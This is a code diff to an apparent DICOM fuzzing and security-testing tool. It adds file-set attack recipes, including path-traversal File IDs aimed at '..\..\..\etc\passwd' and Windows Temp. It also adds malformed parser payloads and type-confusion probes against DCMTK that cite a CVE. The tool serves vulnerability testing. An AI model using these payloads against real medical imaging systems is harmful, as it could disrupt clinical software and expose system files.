@@ -110,18 +110,35 @@ Example:
         save_seed(result.payload)
 """
 
-from dataclasses import dataclass, field
+from dataclasses import dataclass
 from typing import Any, Dict, Generator, List, Optional, Tuple, Union
 import base64
+import io
 import random
 import struct
 import os
+import zipfile
+import zlib
 
 from .element import Element, Dataset, Tag, VR
 from .corruptor import Corruptor, Override, Injection, InjectionPoint
 from .pixel import EncapsulatedPixelData, Fragment
-from .file import DicomFile
+from .file import (
+    CARRIER_UID_ROOT,
+    DICM_PREFIX,
+    EXPLICIT_VR_LE_UID,
+    FILE_META_VERSION,
+    IMPLEMENTATION_CLASS_UID,
+    PART10_PREAMBLE_LEN,
+    DicomFile,
+    minimal_dataset,
+    part10_file,
+    secondary_capture_carrier,
+    standard_file_meta,
+)
+from .fileset import FileSetMutation, build_dicomdir_traversal_payload
 from .monitor import ProtocolMonitor
+from .results import AttackResult, AttackVerdict
 from .transport import REGION_DATA_SET, REGION_WHOLE_FILE
 from .polyglot import (
     ELF_HEADER_LEN, ELF_PHDR_LEN, ELF_TYPE_DYN, ELF_TYPE_EXEC, FILE_ALIGNMENT,
@@ -138,7 +155,7 @@ try:
         C_ECHO_RQ, C_ECHO_RSP, C_STORE_RQ, C_FIND_RQ, C_MOVE_RQ,
         N_CREATE_RQ, N_SET_RQ, N_ACTION_RQ, N_GET_RQ, N_DELETE_RQ,
         N_EVENT_REPORT_RQ,
-        PresentationDataValueItem, DICOMSocket,
+        PresentationDataValueItem,
         DICOMVariableItem, DICOMApplicationContext, DICOMUserInformation,
         DICOMPresentationContextRQ, DICOMAbstractSyntax, DICOMTransferSyntax,
         DICOMMaximumLength, DICOMImplementationClassUID,
@@ -165,11 +182,12 @@ except Exception:
     CT_IMAGE_STORAGE_SOP_CLASS_UID = '1.2.840.10008.5.1.4.1.1.2'
     MR_IMAGE_STORAGE_SOP_CLASS_UID = '1.2.840.10008.5.1.4.1.1.4'
     SECONDARY_CAPTURE_SOP_CLASS_UID = '1.2.840.10008.5.1.4.1.1.7'
-    MODALITY_WORKLIST_FIND_SOP_CLASS_UID = '1.2.840.10008.5.1.4.32.1'
+    MODALITY_WORKLIST_FIND_SOP_CLASS_UID = '1.2.840.10008.5.1.4.31'
     IMPLEMENTATION_CLASS_UID = '1.2.3.4.5.6.7.8.9'
 
 try:
-    from scapy.packet import raw, fuzz, Packet
+    from scapy.compat import raw
+    from scapy.packet import fuzz, Packet
     from scapy.volatile import RandByte, RandShort, RandInt, RandString
     SCAPY_PACKET_AVAILABLE = True
 except Exception:
@@ -180,6 +198,7 @@ except Exception:
 SCAPY_AVAILABLE = SCAPY_DICOM_AVAILABLE and SCAPY_PACKET_AVAILABLE
 
 __all__ = [
+    'AttackVerdict',
     'AttackResult',
     # Attack pattern classes
     'ParserAttacks',
@@ -192,7 +211,10 @@ __all__ = [
     'PathTraversalAttacks',
     'StateMachineAttacks',
     'DimseNAttacks',
+    'FileSetAttack',
+    'FileSetAttacks',
     'CVEAttacks',
+    'FuzzerRegressionAttacks',
     # Seed generators (corpus emitters for AFL++/AFLNet; not fuzzing engines)
     'ProtocolSeedGenerator',
     'TargetedSeedGenerator',
@@ -203,187 +225,286 @@ __all__ = [
 ]
 
 
-@dataclass
-class AttackResult:
-    """Result of an attack test."""
+# =============================================================================
+# File-set Attacks - multi-file PS3.10/PS3.11 media recipes
+# =============================================================================
+
+@dataclass(frozen=True)
+class FileSetAttack:
+    """A recipe materialized by ``c-scare media attacks``.
+
+    File-set attacks are directory trees, not byte strings, so they do not use
+    :class:`AttackResult` and are not routed through C-STORE or raw-PDU DAST.
+    """
+
     name: str
-    category: str
-    payload: bytes
+    mutation: FileSetMutation
     description: str
-    expected_behavior: str
-    metadata: Dict[str, Any] = field(default_factory=dict)
-    response: Optional[bytes] = None
-    success: Optional[bool] = None
-    monitor_reports: List[Any] = field(default_factory=list)
-
-    @property
-    def cve(self) -> Optional[str]:
-        """Get CVE reference if present."""
-        return self.metadata.get('cve')
+    expected_issue: str
+    value: Optional[str] = None
+    reference: str = 'DICOM PS3.10 Sections 8.1-8.6'
 
 
-# =============================================================================
-# Part-10 file construction
-# =============================================================================
-#
-# PS3.10 §7.1 makes the File Meta Information a precondition, not decoration:
-# a reader that cannot find (0002,0000) Group Length and (0002,0010) Transfer
-# Syntax UID does not know how to decode the Data Set and is entitled to stop
-# at the header. A payload that skips the meta group therefore never reaches
-# the parser it is aimed at, and the run reports a rejection that proves
-# nothing about the bug under test.
-#
-# These build the conformant carrier once so a payload only has to express its
-# own malformation.
+class FileSetAttacks:
+    """Named logical-media attacks built from a valid pydicom File-set."""
 
-PART10_PREAMBLE_LEN = 128
-DICM_PREFIX = b'DICM'
-FILE_META_VERSION = b'\x00\x01'
-IMPLEMENTATION_CLASS_UID = '1.2.3.4.5.6.7.8.9'
-EXPLICIT_VR_LE_UID = '1.2.840.10008.1.2.1'
+    _CASES = (
+        FileSetAttack(
+            'fileset_path_escape_relative',
+            FileSetMutation.REFERENCED_FILE_ID,
+            'Referenced File ID escapes above the File-set root',
+            'fileset.path-escape', r'..\..\..\TARGET'),
+        FileSetAttack(
+            'fileset_path_escape_posix',
+            FileSetMutation.REFERENCED_FILE_ID,
+            'Referenced File ID targets a POSIX system path',
+            'fileset.path-escape', r'..\..\..\etc\passwd'),
+        FileSetAttack(
+            'fileset_path_escape_windows',
+            FileSetMutation.REFERENCED_FILE_ID,
+            'Referenced File ID targets a Windows temporary path',
+            'fileset.path-escape',
+            r'..\..\..\Windows\Temp\CSCARE'),
+        FileSetAttack(
+            'fileset_file_id_component_too_long',
+            FileSetMutation.FILE_ID_COMPONENT,
+            'File ID component exceeds the eight-character limit',
+            'fileset.file-id-character', 'TOOLONG09'),
+        FileSetAttack(
+            'fileset_file_id_invalid_character',
+            FileSetMutation.FILE_ID_COMPONENT,
+            'File ID component contains a prohibited hyphen',
+            'fileset.file-id-character', 'BAD-NAME'),
+        FileSetAttack(
+            'fileset_file_id_too_deep',
+            FileSetMutation.FILE_ID_DEPTH,
+            'File ID contains nine components instead of at most eight',
+            'fileset.file-id-depth'),
+        FileSetAttack(
+            'fileset_duplicate_referenced_file_id',
+            FileSetMutation.DUPLICATE_FILE_ID,
+            'Two IMAGE records reference the same File ID',
+            'fileset.duplicate-file-id',
+            reference='DICOM PS3.3 Section F.2.1'),
+        FileSetAttack(
+            'fileset_descriptor_path_escape',
+            FileSetMutation.DESCRIPTOR_FILE_ID,
+            'File-set Descriptor File ID escapes above the File-set root',
+            'fileset.descriptor-path-escape',
+            reference='DICOM PS3.3 Table F.3-2'),
+        FileSetAttack(
+            'fileset_missing_descriptor_file',
+            FileSetMutation.MISSING_DESCRIPTOR_FILE,
+            'DICOMDIR references an absent File-set Descriptor File',
+            'fileset.descriptor-missing-file',
+            reference='DICOM PS3.3 Table F.3-2'),
+        FileSetAttack(
+            'fileset_missing_referenced_file',
+            FileSetMutation.MISSING_FILE,
+            'DICOMDIR references an instance absent from the File-set',
+            'fileset.missing-file'),
+        FileSetAttack(
+            'fileset_unreferenced_dicom_file',
+            FileSetMutation.UNREFERENCED_FILE,
+            'File-set contains a DICOM SOP Instance absent from DICOMDIR',
+            'fileset.unreferenced-file'),
+        FileSetAttack(
+            'fileset_corrupt_referenced_file',
+            FileSetMutation.CORRUPT_FILE,
+            'Referenced member is not a parseable DICOM file',
+            'fileset.instance-parse'),
+        FileSetAttack(
+            'fileset_record_type_confusion',
+            FileSetMutation.RECORD_TYPE,
+            'IMAGE SOP Instance is mislabeled as an SR DOCUMENT record',
+            'fileset.record-type',
+            reference='DICOM PS3.3 Sections F.4-F.5'),
+        FileSetAttack(
+            'fileset_missing_patient_id_key',
+            FileSetMutation.DIRECTORY_KEY,
+            'PATIENT record has an empty Type 1 Patient ID key',
+            'fileset.directory-key', 'PATIENT:PatientID',
+            reference='DICOM PS3.3 Table F.5-1'),
+        FileSetAttack(
+            'fileset_missing_study_instance_uid_key',
+            FileSetMutation.DIRECTORY_KEY,
+            'STUDY record has an empty Type 1 Study Instance UID key',
+            'fileset.directory-key', 'STUDY:StudyInstanceUID',
+            reference='DICOM PS3.3 Table F.5-2'),
+        FileSetAttack(
+            'fileset_missing_series_instance_uid_key',
+            FileSetMutation.DIRECTORY_KEY,
+            'SERIES record has an empty Type 1 Series Instance UID key',
+            'fileset.directory-key', 'SERIES:SeriesInstanceUID',
+            reference='DICOM PS3.3 Table F.5-3'),
+        FileSetAttack(
+            'fileset_missing_instance_number_key',
+            FileSetMutation.DIRECTORY_KEY,
+            'IMAGE record has an empty Type 1 Instance Number key',
+            'fileset.directory-key', 'IMAGE:InstanceNumber',
+            reference='DICOM PS3.3 Table F.5-4'),
+        FileSetAttack(
+            'fileset_duplicate_patient_id',
+            FileSetMutation.DUPLICATE_PATIENT_ID,
+            'Two PATIENT records use the same Patient ID',
+            'fileset.patient-id',
+            reference='DICOM PS3.3 Section F.5.1'),
+        FileSetAttack(
+            'fileset_duplicate_study_instance_uid',
+            FileSetMutation.DUPLICATE_STUDY_UID,
+            'Two STUDY records use the same Study Instance UID',
+            'fileset.study-uid',
+            reference='DICOM PS3.3 Section F.5.2'),
+        FileSetAttack(
+            'fileset_duplicate_series_instance_uid',
+            FileSetMutation.DUPLICATE_SERIES_UID,
+            'Two SERIES records use the same Series Instance UID',
+            'fileset.series-uid',
+            reference='DICOM PS3.3 Section F.5.3'),
+        FileSetAttack(
+            'fileset_sop_class_reference_mismatch',
+            FileSetMutation.SOP_CLASS_REFERENCE,
+            'Directory record SOP Class differs from the referenced file',
+            'fileset.sop-class-mismatch'),
+        FileSetAttack(
+            'fileset_sop_instance_reference_mismatch',
+            FileSetMutation.SOP_INSTANCE_REFERENCE,
+            'Directory record SOP Instance differs from the referenced file',
+            'fileset.sop-instance-mismatch'),
+        FileSetAttack(
+            'fileset_transfer_syntax_reference_mismatch',
+            FileSetMutation.TRANSFER_SYNTAX_REFERENCE,
+            'Directory record Transfer Syntax differs from the referenced file',
+            'fileset.transfer-syntax-mismatch'),
+        FileSetAttack(
+            'fileset_profile_transfer_syntax_violation',
+            FileSetMutation.PROFILE_TRANSFER_SYNTAX,
+            'File and directory agree on a syntax forbidden by STD-GEN-CD',
+            'profile.transfer-syntax',
+            reference='DICOM PS3.11 Table D.3-1'),
+        FileSetAttack(
+            'fileset_member_meta_sop_class_mismatch',
+            FileSetMutation.MEMBER_META_SOP_CLASS,
+            'Member File Meta SOP Class differs from the member Data Set',
+            'fileset.member-sop-class',
+            reference='DICOM PS3.10 Table 7.1-1'),
+        FileSetAttack(
+            'fileset_member_meta_sop_instance_mismatch',
+            FileSetMutation.MEMBER_META_SOP_INSTANCE,
+            'Member File Meta SOP Instance differs from the member Data Set',
+            'fileset.member-sop-instance',
+            reference='DICOM PS3.10 Table 7.1-1'),
+        FileSetAttack(
+            'fileset_missing_image_type_directory_key',
+            FileSetMutation.PROFILE_IMAGE_TYPE_KEY,
+            'Referenced image has Image Type but its DICOMDIR record does not',
+            'profile.image-type-key',
+            reference='DICOM PS3.11 Table D.3-2'),
+        FileSetAttack(
+            'fileset_missing_referenced_image_directory_key',
+            FileSetMutation.PROFILE_REFERENCED_IMAGE_KEY,
+            'Referenced image has a Referenced Image Sequence but its '
+            'DICOMDIR record does not',
+            'profile.referenced-image-key',
+            reference='DICOM PS3.11 Table D.3-2'),
+        FileSetAttack(
+            'fileset_forbidden_consistency_flag',
+            FileSetMutation.FILE_SET_CONSISTENCY,
+            'File-set Consistency Flag uses the retired forbidden FFFF value',
+            'fileset.consistency-flag',
+            reference='DICOM PS3.3 Table F.3-3'),
+        FileSetAttack(
+            'fileset_offset_cycle',
+            FileSetMutation.OFFSET_CYCLE,
+            'Directory record next-offset points back to itself',
+            'fileset.offset-cycle'),
+        FileSetAttack(
+            'fileset_offset_missing_target',
+            FileSetMutation.OFFSET_MISSING_TARGET,
+            'Directory record points to an offset with no sequence item',
+            'fileset.offset-target'),
+        FileSetAttack(
+            'fileset_invalid_root_first_offset',
+            FileSetMutation.ROOT_FIRST_OFFSET,
+            'Root Directory Entity first offset has no sequence item',
+            'fileset.offset-root',
+            reference='DICOM PS3.3 Table F.3-3'),
+        FileSetAttack(
+            'fileset_invalid_root_last_offset',
+            FileSetMutation.ROOT_LAST_OFFSET,
+            'Root Directory Entity last offset has no sequence item',
+            'fileset.offset-root',
+            reference='DICOM PS3.3 Table F.3-3'),
+        FileSetAttack(
+            'fileset_orphan_record',
+            FileSetMutation.ORPHAN_RECORD,
+            'A valid directory record is unreachable from the root hierarchy',
+            'fileset.orphan-record'),
+        FileSetAttack(
+            'fileset_inactive_referenced_record',
+            FileSetMutation.INACTIVE_RECORD,
+            'Referenced IMAGE record is linked but marked not in use',
+            'fileset.record-in-use'),
+        FileSetAttack(
+            'fileset_dicomdir_sop_class_mismatch',
+            FileSetMutation.DICOMDIR_SOP_CLASS,
+            'DICOMDIR File Meta claims a non-directory SOP Class',
+            'fileset.dicomdir-sop-class'),
+        FileSetAttack(
+            'fileset_invalid_file_set_uid',
+            FileSetMutation.DICOMDIR_SOP_INSTANCE,
+            'DICOMDIR File Meta contains an invalid File-set UID',
+            'fileset.dicomdir-sop-instance',
+            reference='DICOM PS3.10 Section 8.6'),
+        FileSetAttack(
+            'fileset_invalid_dicomdir_meta_version',
+            FileSetMutation.DICOMDIR_META_VERSION,
+            'DICOMDIR File Meta Information does not indicate version 1',
+            'fileset.dicomdir-meta-version',
+            reference='DICOM PS3.10 Table 7.1-1'),
+        FileSetAttack(
+            'fileset_implicit_vr_dicomdir',
+            FileSetMutation.DICOMDIR_TRANSFER_SYNTAX,
+            'DICOMDIR uses Implicit VR rather than required Explicit VR LE',
+            'fileset.dicomdir-transfer-syntax'),
+        FileSetAttack(
+            'fileset_invalid_file_set_id',
+            FileSetMutation.FILE_SET_ID,
+            'File-set ID uses characters outside the PS3.10 repertoire',
+            'fileset.id'),
+        FileSetAttack(
+            'fileset_missing_dicomdir',
+            FileSetMutation.MISSING_DICOMDIR,
+            'File-set has no DICOMDIR member',
+            'fileset.dicomdir',
+            reference='DICOM PS3.10 Section 8.6'),
+        FileSetAttack(
+            'fileset_misplaced_dicomdir',
+            FileSetMutation.MISPLACED_DICOMDIR,
+            'DICOMDIR exists below the File-set root instead of at the root',
+            'fileset.dicomdir',
+            reference='DICOM PS3.11 Section D.3.3'),
+        FileSetAttack(
+            'fileset_corrupt_dicomdir',
+            FileSetMutation.CORRUPT_DICOMDIR,
+            'DICOMDIR is not a parseable DICOM File',
+            'fileset.dicomdir-parse',
+            reference='DICOM PS3.10 Section 8.6'),
+        FileSetAttack(
+            'fileset_empty_directory',
+            FileSetMutation.EMPTY_DIRECTORY,
+            'STD-GEN-CD DICOMDIR contains no directory records',
+            'fileset.empty-directory'),
+        FileSetAttack(
+            'fileset_duplicate_dicomdir',
+            FileSetMutation.DUPLICATE_DICOMDIR,
+            'File-set contains a second nested DICOMDIR file',
+            'fileset.dicomdir-count'),
+    )
 
-
-def standard_file_meta(sop_class_uid: str = SECONDARY_CAPTURE_SOP_CLASS_UID,
-                       sop_instance_uid: str = '1.2.3.4.5',
-                       transfer_syntax: str = EXPLICIT_VR_LE_UID
-                       ) -> List[Element]:
-    """The Type 1 File Meta elements PS3.10 §7.1 requires, in tag order.
-
-    Returned as a list rather than a Dataset because several payloads need
-    *duplicate* meta elements, which a tag-keyed container cannot hold.
-    """
-    return [
-        Element(0x0002, 0x0001, 'OB', FILE_META_VERSION),
-        Element(0x0002, 0x0002, 'UI', sop_class_uid),
-        Element(0x0002, 0x0003, 'UI', sop_instance_uid),
-        Element(0x0002, 0x0010, 'UI', transfer_syntax),
-        Element(0x0002, 0x0012, 'UI', IMPLEMENTATION_CLASS_UID),
-    ]
-
-
-def part10_file(meta_elements: List[Element], dataset: bytes = b'',
-                preamble: bytes = b'\x00' * PART10_PREAMBLE_LEN,
-                group_length: Optional[int] = None) -> bytes:
-    """A Part-10 file whose File Meta group is exactly ``meta_elements``.
-
-    Emits the 128-byte preamble, the ``DICM`` prefix, a correct (0002,0000)
-    Group Length over the encoded group, then the Data Set. The File Meta
-    group is always Explicit VR Little Endian regardless of what
-    (0002,0010) declares for the Data Set, per PS3.10 §7.1.
-
-    Unlike :class:`DicomFile`'s builder this does not deduplicate by tag,
-    because several payloads *are* duplicate meta elements — and a group
-    length that spans them is exactly what gets a strict reader far enough to
-    insert the second one. Pass ``group_length`` to state a value other than
-    the truth, for payloads whose malformation is the length itself.
-    """
-    body = b''.join(e.encode(implicit_vr=False, little_endian=True)
-                    for e in meta_elements)
-    declared = len(body) if group_length is None else group_length
-    header = Element(0x0002, 0x0000, 'UL', declared).encode(
-        implicit_vr=False, little_endian=True)
-    return (preamble[:PART10_PREAMBLE_LEN].ljust(PART10_PREAMBLE_LEN, b'\x00')
-            + DICM_PREFIX + header + body + dataset)
-
-
-#: Fixed UID root for synthesised carriers, so a run is reproducible and the
-#: objects are traceable to this tool rather than colliding with real studies.
-CARRIER_UID_ROOT = '1.2.826.0.1.3680043.10.1337'
-
-
-def secondary_capture_carrier(rows: int = 16, columns: int = 16,
-                              sop_instance_uid: str = None,
-                              transfer_syntax: str = EXPLICIT_VR_LE_UID
-                              ) -> bytes:
-    """A complete Secondary Capture object a PACS has no reason to refuse.
-
-    Built with pydicom so the encoding is not this project's opinion of the
-    standard. Everything the Secondary Capture IOD makes Type 1 or Type 2 is
-    present — the SOP Common, Patient, Study, Series and General Image
-    modules, plus an Image Pixel module whose Pixel Data length actually
-    matches ``Rows × Columns × SamplesPerPixel × BitsAllocated / 8``.
-
-    That last part is the difference between a carrier and a stub. An archive
-    validates against the IOD before it looks at anything else, so a synthetic
-    object missing Study/Series UIDs or Pixel Data is rejected as incomplete
-    and an embedded payload never gets read. Requiring a real image also makes
-    the polyglot honest: it is what a technologist would see rendered.
-    """
-    from io import BytesIO
-
-    import pydicom
-    from pydicom.dataset import Dataset as PydicomDataset, FileMetaDataset
-
-    instance = sop_instance_uid or f'{CARRIER_UID_ROOT}.1.1'
-
-    meta = FileMetaDataset()
-    meta.MediaStorageSOPClassUID = SECONDARY_CAPTURE_SOP_CLASS_UID
-    meta.MediaStorageSOPInstanceUID = instance
-    meta.TransferSyntaxUID = transfer_syntax
-    meta.ImplementationClassUID = IMPLEMENTATION_CLASS_UID
-
-    ds = PydicomDataset()
-    ds.file_meta = meta
-    ds.preamble = b'\x00' * PART10_PREAMBLE_LEN
-
-    # SOP Common — the dataset UIDs must agree with the File Meta group, or a
-    # receiver that cross-checks them rejects the object.
-    ds.SOPClassUID = SECONDARY_CAPTURE_SOP_CLASS_UID
-    ds.SOPInstanceUID = instance
-    ds.SpecificCharacterSet = 'ISO_IR 100'
-
-    # Patient / Study / Series — Type 2 means present, and may be empty; the
-    # UID chain is Type 1 and may not.
-    ds.PatientName = 'Test^Polyglot'
-    ds.PatientID = 'C-SCARE-0001'
-    ds.PatientBirthDate = ''
-    ds.PatientSex = ''
-    ds.StudyInstanceUID = f'{CARRIER_UID_ROOT}.1'
-    ds.SeriesInstanceUID = f'{CARRIER_UID_ROOT}.1.2'
-    ds.StudyDate = '20260101'
-    ds.StudyTime = '120000'
-    ds.AccessionNumber = ''
-    ds.ReferringPhysicianName = ''
-    ds.StudyID = '1'
-    ds.SeriesNumber = '1'
-    ds.InstanceNumber = '1'
-    ds.Modality = 'OT'
-    ds.ConversionType = 'WSD'          # Type 1 for Secondary Capture
-
-    # Image Pixel module. A simple gradient rather than a constant fill, so the
-    # rendered image is visibly an image and the pixel data has an ordinary
-    # byte distribution instead of a flat one.
-    ds.SamplesPerPixel = 1
-    ds.PhotometricInterpretation = 'MONOCHROME2'
-    ds.Rows = rows
-    ds.Columns = columns
-    ds.BitsAllocated = 8
-    ds.BitsStored = 8
-    ds.HighBit = 7
-    ds.PixelRepresentation = 0
-    ds.PixelData = bytes(
-        ((x * 255) // max(columns - 1, 1) + (y * 255) // max(rows - 1, 1)) // 2
-        for y in range(rows) for x in range(columns))
-
-    buffer = BytesIO()
-    ds.save_as(buffer, enforce_file_format=True)
-    return buffer.getvalue()
-
-
-def minimal_dataset() -> bytes:
-    """A small conformant Secondary Capture Data Set, in ascending tag order.
-
-    Payloads whose malformation lives in the File Meta group still need a Data
-    Set after it: the meta group is a header *for* something, and a reader
-    that clears it with nothing behind it has not exercised the parser.
-    """
-    return b''.join(e.encode(implicit_vr=False, little_endian=True) for e in [
-        Element(0x0008, 0x0016, 'UI', SECONDARY_CAPTURE_SOP_CLASS_UID),
-        Element(0x0008, 0x0018, 'UI', '1.2.3.4.5'),
-        Element(0x0008, 0x0060, 'CS', 'OT'),
-        Element(0x0010, 0x0010, 'PN', 'Doe^John'),
-        Element(0x0010, 0x0020, 'LO', '12345'),
-    ])
+    @classmethod
+    def all(cls) -> Generator[FileSetAttack, None, None]:
+        yield from cls._CASES
 
 
 # =============================================================================
@@ -416,11 +537,18 @@ class ParserAttacks:
         )
     
     @staticmethod
-    def length_overflow(declared: int = 0xFFFFFFFF, actual: int = 10) -> AttackResult:
-        """Length field larger than actual data."""
+    def length_overflow(declared: int = 0xFFFFFFFE, actual: int = 10) -> AttackResult:
+        """Length field larger than actual data.
+
+        Uses 32-bit string VR UT when ``declared > 0xFFFF`` so Explicit VR
+        parsers read the 4-byte length field rather than reading the 2 reserved
+        bytes after a 16-bit VR (like PN) as a zero length.
+        """
+        vr = 'UT' if declared > 0xFFFF else 'PN'
+        tag = 0x00104000 if vr == 'UT' else 0x00100010
         ds = Dataset() / Element.raw(
-            tag=0x00100010,
-            vr='PN',
+            tag=tag,
+            vr=vr,
             length=declared,
             value=b'X' * actual
         )
@@ -430,7 +558,8 @@ class ParserAttacks:
             payload=ds.encode(),
             description=f'Declared length {declared:#x}, actual {actual}',
             expected_behavior='Parser should detect length mismatch',
-            metadata={'declared': declared, 'actual': actual}
+            metadata={'declared': declared, 'actual': actual,
+                      'bug_class': 'length-overflow'}
         )
     
     @staticmethod
@@ -448,17 +577,23 @@ class ParserAttacks:
             payload=ds.encode(),
             description=f'Declared length {declared}, actual {actual}',
             expected_behavior='Parser may read beyond declared boundary',
-            metadata={'declared': declared, 'actual': actual}
+            metadata={'declared': declared, 'actual': actual,
+                      'bug_class': 'length-mismatch'}
         )
     
     @staticmethod
     def undefined_length_abuse() -> AttackResult:
-        """Undefined length without proper delimitation."""
-        data = struct.pack('<HH', 0x0010, 0x0010)  # Tag
-        data += b'LO'  # VR
+        """Undefined length without proper delimitation.
+
+        Uses 32-bit VR OB on (7FE0,0010) Pixel Data so Explicit VR parsers read
+        the 4-byte 0xFFFFFFFF undefined length (a 16-bit VR like LO has no
+        reserved field, so ``LO\\x00\\x00`` would be read as length 0).
+        """
+        data = struct.pack('<HH', 0x7FE0, 0x0010)  # Pixel Data tag
+        data += b'OB'  # 32-bit VR supporting undefined length
         data += b'\x00\x00'  # Reserved
         data += struct.pack('<I', 0xFFFFFFFF)  # Undefined length
-        data += b'AAAA' * 100  # Data without delimiter
+        data += b'AAAA' * 100  # Data without item/sequence delimiter
         
         return AttackResult(
             name='undefined_length_abuse',
@@ -517,6 +652,7 @@ class ParserAttacks:
             description='Tags in descending order',
             expected_behavior='Parser should reject or sort',
             metadata={
+                'preserve_element_order': True,
                 'coverage_scope': 'element-ordering',
                 'bug_class': 'descending-tag-order',
                 'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
@@ -595,15 +731,14 @@ class ParserAttacks:
     
     @staticmethod
     def unicode_expansion() -> AttackResult:
-        """Short UTF-8 that expands to long UTF-16."""
-        # UTF-8 sequences that expand significantly
-        value = '\u0100' * 1000  # Each char is 2 bytes UTF-8, 2 bytes UTF-16
-        ds = Dataset() / Element(0x0010, 0x0010, 'PN', value)
-        
+        """Non-ASCII text for character conversion testing."""
+        dataset = Dataset()
+        dataset.add(0x0008, 0x0005, 'CS', 'ISO_IR 192')
+        dataset.add(0x0010, 0x0010, 'PN', b'\xc4\x80' * 1000)
         return AttackResult(
             name='unicode_expansion',
             category='parser',
-            payload=ds.encode(),
+            payload=dataset.encode(),
             description='Unicode that may expand during conversion',
             expected_behavior='Parser should handle encoding safely',
             metadata={'bug_class': 'charset-expansion'}
@@ -635,9 +770,9 @@ class ParserAttacks:
                 break
             result = attack_fn()
             filepath = os.path.join(output_dir, f'{name}.dcm')
-            
-            file_data = b'\x00' * 128 + b'DICM' + result.payload
-            
+
+            file_data = part10_file(standard_file_meta(), dataset=result.payload)
+
             with open(filepath, 'wb') as f:
                 f.write(file_data)
             
@@ -710,6 +845,8 @@ class ParserAttacks:
                 'target_field': '(0010,0010) Patient Name',
                 'bug_class': 'transfer-syntax-confusion',
                 'coverage_scope': 'vr-encoding-confusion',
+                'transfer_syntax': IMPLICIT_VR_LITTLE_ENDIAN_UID,
+                'encoded_transfer_syntax': IMPLICIT_VR_LITTLE_ENDIAN_UID,
                 'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
                 'sop_instance_uid': '1.2.3.4.5',
             },
@@ -847,7 +984,7 @@ class ParserAttacks:
         payload = b''
         payload += struct.pack('<HH2sH', 0x0009, 0x0010, b'LO', 8) + b'VENDOR_A'
         payload += struct.pack('<HH2sH', 0x0009, 0x0010, b'LO', 8) + b'VENDOR_B'
-        payload += struct.pack('<HH2sH', 0x0009, 0x1001, b'OB', 4) + b'\xde\xad\xbe\xef'
+        payload += struct.pack('<HH2sHI', 0x0009, 0x1001, b'OB', 0, 4) + b'\xde\xad\xbe\xef'
         return AttackResult(
             name='private_creator_block_collision',
             category='parser',
@@ -860,6 +997,195 @@ class ParserAttacks:
                 'target_field': '(0009,0010) Private Creator',
                 'bug_class': 'private-block-rebinding',
                 'coverage_scope': 'private-creator-reservation',
+                'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
+                'sop_instance_uid': '1.2.3.4.5',
+            },
+        )
+
+    @staticmethod
+    def explicit_vr_dictionary_type_confusion() -> AttackResult:
+        """Standard sequence/numeric tags encoded with wrong Explicit VRs.
+
+        In DCMTK 3.6.6 (dcobject.cc:50), ``dcmPreferVRFromDataDictionary``
+        defaults to ``OFFalse``: ``DcmItem::readTagAndLength`` trusts the
+        2-byte VR sent on the wire and instantiates the corresponding
+        ``DcmElement`` subclass (e.g. ``DcmLongString`` for ``LO``). Any
+        downstream consumer that looks up a known tag via ``search()`` or
+        ``findAndGetElement()`` and performs an unchecked C-style cast to
+        ``DcmSequenceOfItems*`` or ``DcmUnsignedShort*`` triggers CWE-843
+        type confusion.
+        """
+        payload = b''.join([
+            Element(0x0008, 0x0016, 'UI', SECONDARY_CAPTURE_SOP_CLASS_UID).encode(),
+            Element(0x0008, 0x0018, 'UI', '1.2.3.4.5').encode(),
+            Element.raw(0x00081115, b'LO', b'NOT_A_SEQUENCE').encode(),
+            Element.raw(0x00081140, b'LO', b'NOT_AN_IMAGE_SEQ').encode(),
+            Element.raw(0x00280010, b'LO', b'NOT_UINT16').encode(),
+            Element.raw(0x00280011, b'LO', b'NOT_UINT16').encode(),
+            Element.raw(0x00283010, b'LO', b'NOT_VOI_LUT_SQ').encode(),
+        ])
+        return AttackResult(
+            name='explicit_vr_dictionary_type_confusion',
+            category='parser',
+            payload=payload,
+            description='Standard sequence/numeric tags ((0008,1115), '
+                        '(0008,1140), (0028,0010), (0028,0011), (0028,3010)) '
+                        'encoded with Explicit VR LO to probe unchecked '
+                        'DcmElement subclass casts when '
+                        'dcmPreferVRFromDataDictionary is OFFalse',
+            expected_behavior='Parser and consumers must check element VR/ident() '
+                              'before downcasting DcmElement pointers',
+            metadata={
+                'target_field': '(0008,1115)/(0028,0010)/(0028,3010)',
+                'bug_class': 'type-confusion',
+                'coverage_scope': 'explicit-vr-vs-dictionary-type',
+                'cve_related': 'CVE-2024-28130',
+                'transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
+                'encoded_transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
+                'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
+                'sop_instance_uid': '1.2.3.4.5',
+            },
+        )
+
+    @staticmethod
+    def functional_group_path_nonleaf_confusion() -> AttackResult:
+        """SharedFunctionalGroupsSequence (5200,9229) paths with non-leaf / wrong-VR nodes.
+
+        Targets ``DcmTreeNode::readValues`` (``DcmPathProcessor::findOrCreatePath``)
+        when evaluating configured ``InstanceType3Paths`` such as
+        ``SharedFunctionalGroupsSequence[0].CTAcquisitionDetailsSequence[0].GantryDetectorTilt``
+        and ``SharedFunctionalGroupsSequence[0].PixelMeasuresSequence[0].SliceThickness``.
+        Encoding leaf target ``(0018,1120) GantryDetectorTilt`` as an ``SQ``
+        (``!obj->isLeaf()``) and intermediate sequence ``(0028,9110)`` as ``LO``
+        exercises the non-leaf and path-mismatch branches in ``DcmTreeNode.cpp``.
+        """
+        empty_sq = struct.pack('<HH2sHI', 0x0018, 0x1120, b'SQ', 0, 0)
+        ct_acq_item = struct.pack('<HHI', 0xFFFE, 0xE000, len(empty_sq)) + empty_sq
+        ct_acq_sq = (struct.pack('<HH2sHI', 0x0018, 0x9321, b'SQ', 0, len(ct_acq_item))
+                     + ct_acq_item)
+        pix_meas_lo = Element.raw(0x00289110, b'LO', b'NOT_A_SEQUENCE').encode()
+        voi_win_sq = struct.pack('<HH2sHI', 0x0028, 0x1050, b'SQ', 0, 0)
+        voi_item = struct.pack('<HHI', 0xFFFE, 0xE000, len(voi_win_sq)) + voi_win_sq
+        frame_voi_sq = (struct.pack('<HH2sHI', 0x0028, 0x9132, b'SQ', 0, len(voi_item))
+                        + voi_item)
+        shared_body = ct_acq_sq + pix_meas_lo + frame_voi_sq
